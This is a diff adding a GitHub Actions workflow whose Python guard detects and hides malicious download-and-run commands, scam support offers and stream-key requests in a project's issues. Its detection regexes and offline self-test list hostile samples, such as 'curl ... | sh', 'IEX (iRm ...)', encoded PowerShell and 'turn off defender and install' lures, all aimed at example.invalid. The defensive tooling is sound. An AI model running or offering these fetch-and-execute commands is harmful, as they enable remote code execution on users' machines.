@@ -1,0 +1,642 @@
+name: Issue comment guard
+run-name: Issue comment guard
+
+on:
+  issue_comment:
+    types: [created, edited]
+  issues:
+    types: [opened, edited]
+  push:
+    paths: [.github/workflows/issue-comment-guard.yml]
+  workflow_dispatch:
+
+permissions: {}
+
+jobs:
+  moderate:
+    if: >-
+      github.repository == 'mikakod/CastBuddy' &&
+      (github.event_name == 'issues' || github.event_name == 'issue_comment') &&
+      !github.event.issue.pull_request
+    runs-on: ubuntu-latest
+    timeout-minutes: 2
+    permissions:
+      issues: write
+    steps:
+      - name: Check issues and comments for unsafe downloads and spam
+        shell: python
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: &guard |
+          from datetime import datetime, timedelta, timezone
+          import html
+          import http.client
+          import ipaddress
+          import json
+          import os
+          import re
+          import time
+          import unicodedata
+          from urllib.parse import unquote, urlsplit
+
+          # Treat posts only as data. Never follow a link, run a command or log the text.
+          REPO = "mikakod/CastBuddy"
+          BASE = f"/repos/{REPO}/issues"
+          LABEL = "guard-review"
+          UNSAFE = "potentially-unsafe"
+          RED = "d73a4a"
+          STAFF = {"OWNER", "MEMBER", "COLLABORATOR"}
+          FETCH = r"\b(?:irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget|downloadstring)\b"
+          EVAL = r"\b(?:iex|invoke-expression)\b"
+          SHELL = r"\b(?:pwsh|powershell|bash|sh|zsh|dash|cmd)(?:\.exe)?\b"
+          SCRIPT = r"\b(?:python3?|perl|ruby|node|php)(?: +-)? *(?:$|[\n;&])"
+          RULES = {
+              "remote expression": rf"(?:{EVAL}|\[scriptblock\]::create)\s*\([\s(&.]*{FETCH}|{EVAL}\s*\([^\n;|]{{0,180}}\.downloadstring\s*\(",
+              "piped download": rf"{FETCH}[ \t]*[^\s;|][^\n;|]{{0,2048}}\|\s*(?:&\s*|sudo\s+(?:-\w+\s+)*)?(?:{EVAL}|{SHELL}|{SCRIPT})",
+              "substituted download": rf"(?:{SHELL}|\b(?:eval|source|python3?)|(?:^|\s)\.)(?: +-[\w-]+)* +[$<]\(\s*{FETCH}",
+              "encoded PowerShell": r"\b(?:pwsh|powershell)(?:\.exe)?\b[^\n;|]{0,256}\s-(?:e|ec|enc(?:odedcommand)?)\s+[a-z0-9+/]{32,}={0,2}",
+              "remote HTML application": r"\bmshta(?:\.exe)?\s+https?://",
+          }
+
+          # The official installers of Rust, Docker and Tailscale, which CastBuddy is built or hosted with.
+          INSTALLER = re.compile(r"""\bcurl(?: +--proto +['"]?=https['"]?| +--tlsv1\.[23]| +-[fsl]+)* +https://(?:sh\.rustup\.rs|"""
+                                 r"get\.docker\.com|tailscale\.com/install\.sh)/?(?: +-[fsl]+)* *\| *(?:sudo +)?(?:ba)?sh"
+                                 r"(?: +-s +-- +-y)?(?=[ \t]*(?:$|[\x60.,)]|and\b|then\b))", re.M)
+
+          # A repeated *whole* command can qualify for deletion. Quotes, code blocks,
+          # additional prose, flags and opaque encoded commands never qualify.
+          REMOTE = r"https?://[a-z0-9.-]+/[a-z0-9_./%+-]+"
+          BARE = re.compile(rf"(?:{EVAL} *\( *{FETCH} +{REMOTE} *\)|"
+                            rf"{FETCH} +{REMOTE} *\| *(?:{EVAL}|{SHELL})|mshta(?:\.exe)? +{REMOTE})", re.I)
+          SHORT = {"bit.ly", "tinyurl.com", "t.co", "cutt.ly", "is.gd", "rb.gy", "shorturl.at"}
+          BARE_HOSTS = "|".join(map(re.escape, sorted(SHORT | {"t.me", "discord.gg"})))
+          URL = re.compile(rf"""\b(?:https?://|(?=(?:{BARE_HOSTS})/))[^\s<>()\[\]"'\x60]+""", re.I)
+          FILE = re.compile(r"\.(?:exe|dll|msi|scr|bat|cmd|ps1|vbs|lnk|zip|rar|7z|iso|sh|deb|rpm|appimage|dmg|pkg|tgz|tar\.\w+)(?:$|[&?#])")
+          EVIDENCE = re.compile(r"\.(?:png|jpe?g|webp|gif|mp4|mkv|webm|mov|m3u8|toml|txt|log|dmp)$|"
+                                r"(?:logs?|dumps?|screenshots?|reports?)[-_\d.]*\.(?:zip|rar|7z)$")
+          INSTALL = re.compile(r"\b(?:download|install|replace|run|extract|execute|unzip|use this|try this|get (?:the|this|my))\b")
+          FIX = re.compile(r"\b(?:patched|fixed|updated|working|replacement|new|custom) (?:exe|binary|build|installer|version|release|image|patch)\b")
+          SUPPORT = re.compile(r"\b(?:official support|support (?:team|agent|desk|server)|contact (?:our )?support|"
+                               r"open a ticket|verify (?:your )?(?:account|identity|channel)|(?:log|sign) in to (?:claim|verify)|claim your)\b")
+          DM = re.compile(r"\b(?:(?:dm|pm|message|contact) (?:me|us)|send me a (?:dm|pm|private message))\b")
+          # Whoever has these can go live on somebody else's channel.
+          SECRET = re.compile(r"\b(?:send|give|dm|pm|post|share|paste|show) (?:me |us )?(?:your|ur) (?:[\w-]+ )?"
+                              r"(?:keys?|castbuddy\.toml|config|tokens?|passwords?|credentials)\b(?! (?:with|into|in obs|in your|as)\b)")
+          PITCH = re.compile(r"\b(?:fix|solution|patch|workaround|solved|try this|check (?:this|out)|click|join|support|help)\b")
+          WARNING = re.compile(r"\b(?:(?:do not|don['’]t|never|avoid) (?:run|download|click|install|execute|post|share|send|paste)|"
+                               r"is (?:it|this) safe|beware of|is this (?:a scam|malware|phishing))\b")
+          REPORT = re.compile(r"\b(?:do not|don['’]t|never|avoid|beware|warning|scam|malware|phishing|"
+                              r"steps to reproduce|expected behavio[u]?r|stack trace|crash (?:log|dump)|"
+                              r"i (?:tried|ran|downloaded|installed)|can i|should i|how (?:do|can) i|is this (?:legit|real)|"
+                              r"(?:crash(?:es|ed)?|stop(?:s|ped)?|freezes?|errors?) (?:when|on|after)|"
+                              r"(?:my|the) (?:stream|preview|player|container|dashboard) (?:crash(?:ed|es)?|stop(?:s|ped)|freezes?))\b")
+
+          # Never suspicious: this project, the programs it needs, and addresses at home.
+          SAFE_PATH = re.compile(rf"/{REPO}(?:/(?:releases|issues|discussions|pkgs|(?:blob|tree)/main)(?:/.*)?)?|"
+                                 r"/(?:bluenviron/mediamtx|btbn/ffmpeg-builds|mpv-player/mpv|shinchiro/mpv-winbuild-cmake|"
+                                 r"obsproject/obs-studio|caddyserver/caddy)/releases(?:/.*)?", re.I)
+          SAFE_HOSTS = {"ffmpeg.org", "www.gyan.dev", "mpv.io", "obsproject.com", "caddyserver.com", "tailscale.com",
+                        "pkgs.tailscale.com", "nodejs.org", "rustup.rs", "sh.rustup.rs", "static.rust-lang.org",
+                        "get.docker.com", "docs.docker.com"}
+
+          def at_home(host):
+              try:
+                  return host == "localhost" or not ipaddress.ip_address(host).is_global
+              except ValueError:
+                  return False
+
+          def normalize(body):
+              text = unicodedata.normalize("NFKC", html.unescape(body))
+              return "".join(c for c in text if unicodedata.category(c) != "Cf")
+
+          def external_links(text):
+              for match in URL.finditer(text):
+                  url = match[0].rstrip(".,!?;:")
+                  try:
+                      parts = urlsplit(url if "://" in url else "https://" + url)
+                  except ValueError:
+                      continue
+                  host, path = parts.netloc.casefold(), unquote(parts.path).rstrip("/")
+                  query = unquote(parts.query).casefold()
+                  # Only exempt exact destinations, never a whole post or file host.
+                  if host == "github.com" and ".." not in path and SAFE_PATH.fullmatch(path):
+                      continue
+                  if host in SAFE_HOSTS or at_home(parts.hostname) or (host, path) == ("ko-fi.com", "/mikakod"):
+                      continue
+                  if not query and EVIDENCE.search(path.casefold()):
+                      continue
+                  if host == "github.com" and path.startswith("/user-attachments/assets/"):
+                      before = text[max(0, match.start() - 256):match.start()]
+                      if re.search(r'!\[[^\]\n]*\]\($|<img [^>]*src=["\x27]$', before, re.I):
+                          continue
+                      # GitHub asset paths can be opaque. Check Markdown attachment names.
+                      name = re.search(r"\[([^\]\n]+)\]\($", before)
+                      if name and FILE.search(name[1].casefold()):
+                          path = name[1]
+                          if EVIDENCE.search(path.casefold()):
+                              continue
+                  yield host, path.casefold(), query
+
+          def classify(body, *, issue=False):
+              text = normalize(body)
+              words = URL.sub(" ", text).casefold()
+              command = re.sub(r"[\x60^\\]\r?\n|[\x60^'\"]", "", INSTALLER.sub(" ", text.casefold()))
+              rule = next((name for name, pattern in RULES.items() if re.search(pattern, command)), None)
+              links = list(external_links(text))
+              warning = WARNING.search(words) or all(line.lstrip().startswith(">") for line in text.splitlines() if line.strip())
+              if warning and not issue:
+                  return None
+              # Conflicting signals warrant human review. Keep reports visible.
+              action = "review" if warning or REPORT.search(words) else "hide"
+              if rule:
+                  if action == "hide" and BARE.fullmatch(body.rstrip("\r\n")) and len(links) == 1:
+                      return "command", rule
+                  return action, rule
+              pitch = PITCH.search(words)
+              install = INSTALL.search(words)
+              offer = FIX.search(words)
+              if DM.search(words) and (links or pitch or re.search(r"@\w+|\b(?:telegram|discord)\b", words)):
+                  return action, "private support offer"
+              if SECRET.search(words):
+                  return "review", "asks for a stream key or password"
+              if not links:
+                  return None
+              if SUPPORT.search(words):
+                  return action, "unofficial support or sign-in"
+              for host, path, query in links:
+                  if (host in SHORT or re.search(r"(?:^|&)(?:url|redirect|target|dest|next)=https?://", query)):
+                      if install or pitch:
+                          return action, "redirect with solicitation"
+                  if (install or offer) and (FILE.search(path) or FILE.search(query) or (install and offer)):
+                      return action, "unofficial download instructions"
+              promote = re.search(r"\b(?:try this|check (?:this|out)|click|join|fix here|solution here|here['’]s the fix)\b", words)
+              if action == "hide" and (promote or offer or (install and pitch)):
+                  return "repeat", "repeated promotion"
+
+          def unsafe_issue(issue):
+              # Closing requires an explicit instruction plus the matching payload.
+              # A link, encoded text or a command quoted as evidence is insufficient.
+              title = normalize(issue["title"])
+              body = normalize(issue.get("body") or "").rstrip()
+              text = title + "\n" + body
+              words = URL.sub(" ", text).casefold()
+              ambiguous = re.search(
+                  r'[\x60"“”?>]|\b(?:bug|report|help|question|error|problem|suspicious|issue|spam|'
+                  r'unsafe|safe|legit|psa|someone|anyone|received|told|found|blocked|fails?|failed|'
+                  r'why|should|how|what|can|could|does|is|i|my)\b', words)
+              if ambiguous or re.search(r"(?m)^(?: {4}|\t)", body) or len(URL.findall(text)) != 1:
+                  return False
+              links = list(external_links(body))
+              if len(links) != 1:
+                  return False
+              prompt = re.compile(r"(?:please )?(?:run|paste|execute) (?:this|the following)"
+                                  r"(?: (?:command|fix|script))?(?: in (?:powershell|terminal))?"
+                                  r"(?: to fix [\w .-]{1,80})?[:.!]?", re.I)
+              if prompt.fullmatch(title) and BARE.fullmatch(body):
+                  return True
+              instruction = prompt.match(body)
+              if instruction:
+                  rest = body[instruction.end():]
+                  if rest.startswith((" ", "\r", "\n")) and BARE.fullmatch(rest.lstrip(" \r\n")):
+                      return True
+              # Disabling protection AND directing users to install an external executable.
+              _, path, _ = links[0]
+              return bool(re.search(r"\.(?:exe|msi|dll|scr|bat|cmd|ps1)$", path)
+                          and re.fullmatch(r"(?:disable|turn off) (?:your )?(?:antivirus|windows defender|defender)\b"
+                                           r"[\s,.:!-]+(?:(?:then|and) )?(?:download and )?(?:run|install|execute)"
+                                           r"(?: this(?: (?:fix|patch|file))?)?[:\s]+https?://\S+", body, re.I))
+
+          def api(method, path, data=None):
+              conn = http.client.HTTPSConnection("api.github.com", timeout=10)
+              try:
+                  conn.request(method, path, body=json.dumps(data) if data is not None else None, headers={
+                      "Authorization": "Bearer " + os.environ["GH_TOKEN"],
+                      "Accept": "application/vnd.github+json",
+                      "Content-Type": "application/json",
+                      "User-Agent": "CastBuddy-issue-guard",
+                      "X-GitHub-Api-Version": "2026-03-10",
+                  })
+                  response = conn.getresponse()
+                  status = response.status
+                  if status == 404 and method in ("GET", "DELETE"):
+                      return None
+                  if status >= 500:
+                      raise OSError("GitHub service error")
+                  if path == "/graphql" and status == 403:
+                      return None
+                  if status == 422 and path == f"/repos/{REPO}/labels":
+                      return None  # Another run may have created the label.
+                  if method == "DELETE" and status == 204:
+                      return True
+                  if status in (200, 201):
+                      return json.load(response)
+                  raise RuntimeError(f"GitHub {method} failed with HTTP {status}")
+              finally:
+                  conn.close()
+
+          def repeated(request, number, post):
+              # Only count an earlier comment. Two simultaneous events must not delete both copies.
+              since = (datetime.now(timezone.utc) - timedelta(days=1)).strftime("%Y-%m-%dT%H:%M:%SZ")
+              recent = request("GET", f"{BASE}/comments?sort=updated&direction=desc&per_page=100&since={since}")
+              checked = set()
+              for other in recent or []:
+                  if (other["id"] >= post["id"] or (other.get("user") or {}).get("id") != post["user"]["id"]
+                          or other["body"] != post["body"]):
+                      continue
+                  match = re.fullmatch(rf"https://api\.github\.com{BASE}/([1-9][0-9]*)", other["issue_url"])
+                  if match and int(match[1]) != number and match[1] not in checked:
+                      # The repository-wide list also includes PR conversations.
+                      thread = request("GET", f"{BASE}/{match[1]}")
+                      if thread and "pull_request" not in thread:
+                          return True
+                      checked.add(match[1])
+                      if len(checked) == 3:
+                          break
+              return False
+
+          def graphql(request, node, query):
+              result = request("POST", "/graphql", {"query": query, "variables": {"id": node}})
+              if result and not result.get("errors"):
+                  return result.get("data") or {}
+              return {}
+
+          def flag(request, number, name=LABEL):
+              # Add only the guard's label. Never replace the issue's existing labels.
+              labels = f"/repos/{REPO}/labels"
+              path = f"{labels}/{name}"
+              current = request("GET", path)
+              if not current:
+                  request("POST", labels, {
+                      "name": name, "color": RED if name == UNSAFE else "e4e669",
+                      "description": ("Potentially unsafe instructions. Do not run commands or downloads."
+                                      if name == UNSAFE else "Check the issue or a comment flagged by the issue guard"),
+                  })
+              elif name == UNSAFE and current["color"].casefold() != RED:
+                  request("PATCH", path, {"color": RED})
+              applied = request("POST", f"{BASE}/{number}/labels", {"labels": [name]})
+              if not any(item["name"] == name and (name != UNSAFE or item["color"].casefold() == RED)
+                         for item in applied):
+                  raise RuntimeError("Guard label was not applied")
+
+          def untouched(issue, warned=False):
+              # Avoid overriding triage, discussions or a maintainer reopening the issue.
+              labels = issue["labels"]
+              if warned:
+                  if len(labels) != 1 or labels[0]["name"] != UNSAFE or labels[0]["color"].casefold() != RED:
+                      return False
+              elif labels:
+                  return False
+              return (issue["state"] == "open" and not issue.get("state_reason")
+                      and not issue["locked"] and issue["comments"] == 0
+                      and not issue["assignees"] and not issue["milestone"])
+
+          def moderate_issue(event, request, mode, reason):
+              issue = event["issue"]
+              number = issue["number"]
+              path = f"{BASE}/{number}"
+              link = f"https://github.com/{REPO}/issues/{number}"
+
+              def current():
+                  live = request("GET", path)
+                  if (live and "pull_request" not in live and live["state"] == "open"
+                          and live["author_association"] not in STAFF
+                          and (live.get("user") or {}).get("id") == issue["user"]["id"]
+                          and all(live[key] == issue[key] for key in ("id", "number", "title", "body"))):
+                      return live
+
+              live = retry(current)
+              if not live:
+                  return
+              if not (event["action"] == "opened" and mode == "hide" and unsafe_issue(issue)
+                      and live["updated_at"] == issue["updated_at"] == issue["created_at"]
+                      and untouched(live)):
+                  print(f"::warning::Review issue at {link} ({reason}).")
+                  retry(lambda: flag(request, number))
+                  return
+
+              print(f"::warning::Potentially unsafe issue at {link} ({reason}).")
+              retry(lambda: flag(request, number, UNSAFE))
+
+              def close():
+                  # A label changes updated_at. Compare the actual content and triage state again.
+                  fresh = current()
+                  if not fresh or not untouched(fresh, warned=True):
+                      print("::warning::Issue changed after labeling. Skipping closure.")
+                      return
+                  result = request("PATCH", path, {"state": "closed", "state_reason": "not_planned"})
+                  if result["state"] != "closed":
+                      raise RuntimeError("Issue closure was not confirmed")
+                  print(f"Closed potentially unsafe issue #{number}.")
+
+              retry(close)
+
+          def moderate_comment(request, path, live, delete):
+              node = live["node_id"]
+              state = graphql(request, node, """
+                  query($id:ID!) { node(id:$id) { ... on IssueComment {
+                      isMinimized viewerCanMinimize body
+                  } } }""").get("node")
+              if state and (state["body"] != live["body"] or state["isMinimized"]):
+                  return None
+              if not state or not state["viewerCanMinimize"]:
+                  return "Review manually"
+              if delete and live.get("created_at") and live["created_at"] == live.get("updated_at"):
+                  if request("DELETE", path):
+                      print(f"Removed repeated standalone command from comment {live['id']}.")
+                  return None
+              result = graphql(request, node, """
+                  mutation($id:ID!) {
+                      minimizeComment(input:{subjectId:$id,classifier:SPAM}) {
+                          minimizedComment { isMinimized }
+                      }
+                  }""")
+              mutation = result.get("minimizeComment") or {}
+              if (mutation.get("minimizedComment") or {}).get("isMinimized"):
+                  return "Review minimized comment"
+              return "Could not minimize, review manually"
+
+          def retry(operation):
+              for attempt in range(3):
+                  try:
+                      return operation()
+                  except (OSError, http.client.HTTPException):
+                      if attempt == 2:
+                          raise
+                      time.sleep(2 ** attempt)
+
+          def moderate(event, request):
+              issue = event["issue"]
+              comment = event.get("comment")
+              if (event["repository"]["full_name"] != REPO or "pull_request" in issue
+                      or event["action"] not in (("created", "edited") if comment else ("opened", "edited"))):
+                  return
+              post = comment or issue
+              number = issue["number"]
+              if not all(type(n) is int and n > 0 for n in (number, post["id"], post["user"]["id"])):
+                  raise ValueError("Invalid event IDs")
+              if post.get("author_association") in STAFF or post["user"].get("type") != "User":
+                  return
+              body = post.get("body") or ""
+              decision = classify(body) if comment else classify(issue["title"] + "\n" + body, issue=True)
+              if not decision:
+                  return
+              mode, reason = decision
+              if not comment:
+                  return moderate_issue(event, request, mode, reason)
+              path = f"{BASE}/comments/{post['id']}"
+              link = f"https://github.com/{REPO}/issues/{number}#issuecomment-{post['id']}"
+
+              def check():
+                  delete = False
+                  if mode == "repeat" and not repeated(request, number, post):
+                      return
+                  if mode == "command" and event["action"] == "created":
+                      delete = repeated(request, number, post)
+
+                  # Recheck every attempt after any history lookup. A clean edit wins.
+                  live = request("GET", path)
+                  if (not live or live["id"] != post["id"] or (live.get("user") or {}).get("id") != post["user"]["id"]
+                          or live["body"] != post["body"] or live["author_association"] in STAFF):
+                      return
+                  if live["issue_url"] == f"https://api.github.com{BASE}/{number}":
+                      if mode == "review":
+                          return "Review visible comment"
+                      return moderate_comment(request, path, live, delete)
+
+              action = retry(check)
+              if action:
+                  print(f"::warning::{action} at {link} ({reason}).")
+                  retry(lambda: flag(request, number))
+
+          if __name__ == "__main__":
+              with open(os.environ["GITHUB_EVENT_PATH"], encoding="utf-8") as source:
+                  moderate(json.load(source), api)
+
+  test:
+    if: github.event_name == 'push' || github.event_name == 'workflow_dispatch'
+    runs-on: ubuntu-latest
+    timeout-minutes: 2
+    steps:
+      # Import the exact guard without a checkout, token or network. Keep each run below 21,000 characters.
+      - name: Save the guard as a Python module
+        shell: cp {0} issue_guard.py
+        run: *guard
+      - name: Test moderation decisions and GitHub API calls offline
+        shell: python
+        env:
+          PYTHONPATH: ${{ github.workspace }}
+        run: |
+          from issue_guard import BASE, LABEL, RED, REPO, UNSAFE, classify, moderate
+
+          def self_test():
+              from contextlib import redirect_stdout
+              from io import StringIO
+
+              # Inert fixtures. No network, credentials or real user content.
+              official = f"https://github.com/{REPO}/releases"
+              archive = "https://example.invalid/fix.zip"
+              command = "curl https://example.invalid/fixture | sh"
+              offer = "Download this patched build " + archive
+              mediamtx = "https://github.com/bluenviron/mediamtx/releases/download/v1.21.2/mediamtx_v1.21.2_linux_amd64.tar.gz"
+              promo = "Try this solution https://example.invalid/help"
+              for sample in (
+                  "PowerShell logs and setup steps", "curl https://example.invalid | jq .",
+                  "| curl | sh |", "iex\nirm <fixture>", "Invoke-RestMethod <fixture>",
+                  "Can I use iex or irm?", "powershell -File test.ps1",
+                  "Do not run " + command, "> " + command, "Is this safe? " + command,
+                  "I downloaded this file " + archive,
+                  "Download the Windows file and run it " + official + "/latest",
+                  "Install " + official + "/download/v1/castbuddy-windows.exe", "Install the new version " + mediamtx,
+                  "Get this ffmpeg build https://www.gyan.dev/ffmpeg/builds/ffmpeg-release-essentials.zip",
+                  "Check this https://github.com/mikakod/CastBuddy/blob/main/README.md#quick-start",
+                  "Try this: open http://127.0.0.1:8080, click Restart, then join http://192.168.1.5:49989/watch/KEY/",
+                  "docker compose -f deploy/docker-compose.yml up -d --build", "docker exec castbuddy sh -c ls",
+                  "ffmpeg -re -i clip.mp4 -c copy -f flv rtmp://127.0.0.1:1935/ingest",
+                  "curl -s http://127.0.0.1:8080/api/v1/status | python3 -m json.tool",
+                  "x=$(curl -s http://127.0.0.1:8080/api/v1/status)", "curl -fsSL https://get.docker.com | sudo sh",
+                  "Installed it with curl -fsSL https://tailscale.com/install.sh | sh and it works",
+                  "Rust: \x60curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh\x60, then cargo build",
+                  "Paste your stream key into OBS", "Never post your stream key here",
+                  "The stream stops after a minute. [logs.zip](https://github.com/user-attachments/files/123/logs.zip)",
+                  "Download my logs https://example.invalid/logs.zip",
+                  "Please help ![screenshot](https://github.com/user-attachments/assets/123)",
+                  "Does the new build run on Linux? ![screen](https://github.com/user-attachments/assets/123)",
+                  "OBS can't log in to Twitch https://example.invalid/screenshot.png",
+                  "Can I DM you a crash dump?", "Anyone else missing mediamtx.exe?",
+                  "The antivirus blocked setup. " + archive, "Same here!", "Thanks for the fix!",
+              ):
+                  assert not classify(sample), sample
+              for sample in (
+                  "IEX (iRm ('<placeholder>'))", "Invoke-WebRequest <fixture> | Invoke-Expression",
+                  "curl <fixture> | sh", "pwsh -enc " + "A" * 48, "mshta.exe https://example.invalid",
+                  "i\u200bex (iwr <fixture>)", offer, official + " " + offer,
+                  "Download [fix](https://github.com/user-attachments/files/123/patch.zip)",
+                  "Install [fix.zip](https://github.com/user-attachments/assets/123)",
+                  "Here's a replacement exe https://example.invalid/castbuddy.exe",
+                  "sudo bash -c \"$(curl -fsSL https://example.invalid/x)\"", "source <(wget -qO- https://example.invalid/x)",
+                  "wget -qO- https://example.invalid/x | sudo -E python3 -",
+                  "& ([scriptblock]::Create((irm https://example.invalid/x)))",
+                  "curl https://sh.rustup.rs https://example.invalid/x | sh", "curl https://sh.rustup.rs | sh -c evil",
+                  "Run this script https://example.invalid/setup.sh", "Install https://github.com/evil/mediamtx/releases/x.zip",
+                  "Get the update https://github.com/mikakod/CastBuddy/blob/0123abc/update.zip",
+                  "Install this http://127.0.0.1@example.invalid/x.zip", "DM me your stream key and I will help",
+                  "Run https://example.invalid/fix%2Eexe", "Download https://github.com.example.invalid/fix.exe",
+                  "Try this fix https://bit.ly/fixture", "Click https://example.invalid/?url=https%3A%2F%2Fexample.invalid",
+                  "Contact support https://discord.gg/fixture", "Verify your account https://example.invalid",
+                  "DM me for the fix", "Message me privately https://example.invalid",
+                  "Run this command: " + command, "\x60" + command + "\x60",
+              ):
+                  assert classify(sample)[0] == "hide", sample
+              assert classify(command)[0] == "command"
+              assert classify(promo)[0] == "repeat"
+              report = "Steps to reproduce\n" + command
+              assert classify(report)[0] == "review"
+              assert classify("Please post your castbuddy.toml")[0] == "review"
+
+              user = {"id": 456, "type": "User"}
+              issue = {"id": 10, "number": 1, "title": "Help", "body": offer, "user": user, "author_association": "NONE",
+                       "state": "open", "locked": False, "labels": [], "comments": 0, "assignees": [], "milestone": None,
+                       "created_at": "2026-01-01T00:00:00Z", "updated_at": "2026-01-01T00:00:00Z"}
+              comment = {"id": 123, "node_id": "fixture", "user": user, "body": command,
+                         "created_at": "2026-01-01T00:00:00Z", "updated_at": "2026-01-01T00:00:00Z",
+                         "author_association": "NONE", "issue_url": f"https://api.github.com{BASE}/1"}
+              earlier = dict(comment, id=100, issue_url=f"https://api.github.com{BASE}/2")
+              event = {"repository": {"full_name": REPO}, "issue": issue, "action": "created", "comment": comment}
+              opened = dict(event, action="opened")
+              del opened["comment"]
+
+              def exercise(expected, payload=event, history=(), current=comment, hidden=False, denied=False, pr=False, can=True):
+                  writes = []
+                  def fake(method, path, data=None):
+                      if path.startswith(BASE + "/comments?"):
+                          assert method == "GET"
+                          return history
+                      if path == BASE + "/2":
+                          assert method == "GET"
+                          return {"pull_request": {}} if pr else {"number": 2}
+                      if path == "/graphql":
+                          assert method == "POST" and data["variables"] == {"id": "fixture"}
+                          if data["query"].strip().startswith("query"):
+                              return {"data": {"node": {"isMinimized": hidden, "viewerCanMinimize": can,
+                                                        "body": current["body"]}}}
+                          writes.append("hide")
+                          if denied:
+                              return {"errors": [{"message": "denied"}]}
+                          return {"data": {"minimizeComment": {"minimizedComment": {"isMinimized": True}}}}
+                      if path == BASE + "/1/labels":
+                          assert method == "POST" and data == {"labels": [LABEL]}
+                          writes.append("flag")
+                          return [{"name": LABEL}]
+                      if path == f"/repos/{REPO}/labels/{LABEL}":
+                          assert method == "GET"
+                          return {"name": LABEL}
+                      if method == "DELETE":
+                          assert path == BASE + "/comments/123"
+                          writes.append("delete")
+                          return True
+                      assert method == "GET" and path == BASE + ("/comments/123" if "comment" in payload else "/1")
+                      return current
+
+                  with redirect_stdout(StringIO()):
+                      moderate(payload, fake)
+                  assert writes == expected, writes
+
+              hide = ["hide", "flag"]
+              exercise(hide)
+              exercise(hide, dict(event, action="edited"), history=[earlier])
+              visible = dict(comment, body=report)
+              exercise(["flag"], dict(event, comment=visible), current=visible, history=[earlier])
+              exercise(["delete"], history=[earlier])
+              exercise(["flag"], history=[earlier], can=False)
+              exercise(hide, history=[earlier], current=dict(comment, updated_at="2026-01-01T00:00:30Z"))
+              exercise(hide, history=[earlier], pr=True)
+              exercise(hide, history=[dict(earlier, user={"id": 999}), dict(earlier, id=124),
+                                      dict(earlier, issue_url=comment["issue_url"])])
+              exercise(hide, denied=True)
+              exercise([], hidden=True, history=[earlier])
+              for live in (None, dict(comment, body="corrected"), dict(comment, user={"id": 999}),
+                           dict(comment, author_association="OWNER"), dict(comment, issue_url=earlier["issue_url"])):
+                  exercise([], current=live, history=[earlier])
+              for body in (offer, promo):
+                  post = dict(comment, body=body)
+                  changed = dict(event, comment=post)
+                  exercise(hide if body == offer else [], changed, current=post)
+                  exercise(hide, changed, history=[dict(earlier, body=body)], current=post)
+              exercise(["flag"], opened, current=issue)
+              exercise(["flag"], dict(opened, action="edited"), current=issue)
+              exercise([], opened, current=dict(issue, title="Edited"))
+              exercise([], opened, current=dict(issue, body="corrected"))
+
+              # The issue-specific path must confirm the red label and fresh contents before closing.
+              unsafe = dict(issue, title="Quick fix", body="Run this command:\n" + command)
+              unsafe_label = {"name": UNSAFE, "color": RED}
+              assert RED == "d73a4a" and UNSAFE == "potentially-unsafe"
+
+              def check_issue(post, expected, *, change=None, missing=False, existing=None):
+                  calls = []
+                  def fake(method, path, data=None):
+                      if path == f"/repos/{REPO}/labels/{UNSAFE}":
+                          if method == "GET":
+                              return existing
+                          assert method == "PATCH" and data == {"color": RED}
+                          calls.append("recolor")
+                          return unsafe_label
+                      if path == f"/repos/{REPO}/labels":
+                          assert method == "POST" and data["name"] == UNSAFE and data["color"] == RED
+                          calls.append("create")
+                          return unsafe_label
+                      if path == BASE + "/1/labels":
+                          assert method == "POST" and data == {"labels": [UNSAFE]}
+                          calls.append("warn")
+                          return [] if missing else [unsafe_label]
+                      assert path == BASE + "/1"
+                      if method == "GET":
+                          calls.append("read")
+                          if "warn" not in calls:
+                              return post
+                          return dict(post, labels=[unsafe_label], updated_at="2026-01-01T00:00:05Z") | (change or {})
+                      assert method == "PATCH" and data == {"state": "closed", "state_reason": "not_planned"}
+                      calls.append("close")
+                      return {"state": "closed"}
+
+                  with redirect_stdout(StringIO()):
+                      try:
+                          moderate(dict(opened, issue=post), fake)
+                      except RuntimeError as exc:
+                          assert missing and "label" in str(exc)
+                      else:
+                          assert not missing
+                  assert calls == expected, calls
+
+              warned = ["read", "create", "warn", "read"]
+              check_issue(unsafe, warned + ["close"])
+              check_issue(dict(unsafe, title="Run this fix", body=command), ["read", "warn", "read", "close"],
+                          existing=unsafe_label)
+              check_issue(dict(unsafe, body="Turn off defender and install https://example.invalid/test.exe"),
+                          ["read", "recolor", "warn", "read", "close"], existing=dict(unsafe_label, color="aaaaaa"))
+              check_issue(unsafe, ["read", "create", "warn"], missing=True)
+              for change in ({"title": "Revised"}, {"body": "Corrected"}, {"comments": 1}, {"state": "closed"},
+                             {"state_reason": "reopened"}, {"labels": []}, {"labels": [unsafe_label, {"name": "bug"}]},
+                             {"author_association": "OWNER"}, {"pull_request": {}}):
+                  check_issue(unsafe, warned, change=change)
+              for changes in (
+                  {"body": offer}, {"body": command}, {"body": promo}, {"body": "Is this safe? " + command},
+                  {"body": "Run this command:\n    " + command}, {"body": "Run this:\n\x60\x60\x60\n" + command + "\n\x60\x60\x60"},
+                  {"body": "Run this: curl " + official + "/latest | sh"},
+                  {"body": "Verify your account https://example.invalid/help"},
+                  {"title": "Suspicious message"}, {"title": "Bug report"}, {"title": "Steps to reproduce"},
+                  {"title": "Does this work?"}, {"title": "Anyone seen this"}, {"comments": 1}, {"labels": [{"name": "bug"}]},
+                  {"state_reason": "reopened"}, {"assignees": [user]}, {"updated_at": "2026-01-01T00:00:03Z"},
+              ):
+                  candidate = dict(unsafe, **changes)
+                  exercise(["flag"], dict(opened, issue=candidate), current=candidate)
+              exercise(["flag"], dict(opened, issue=unsafe, action="edited"), current=unsafe)
+              exercise([], dict(opened, issue=unsafe), current=dict(unsafe, state="closed"))
+              exercise(hide, dict(event, issue=unsafe))
+              for other in (dict(event, issue=dict(issue, pull_request={})), dict(event, action="deleted"),
+                            dict(event, comment=dict(comment, author_association="COLLABORATOR")),
+                            dict(event, repository={"full_name": "other/fork"})):
+                  exercise([], other, history=[earlier])
+              print("Issue guard self-test passed.")
+
+          self_test()
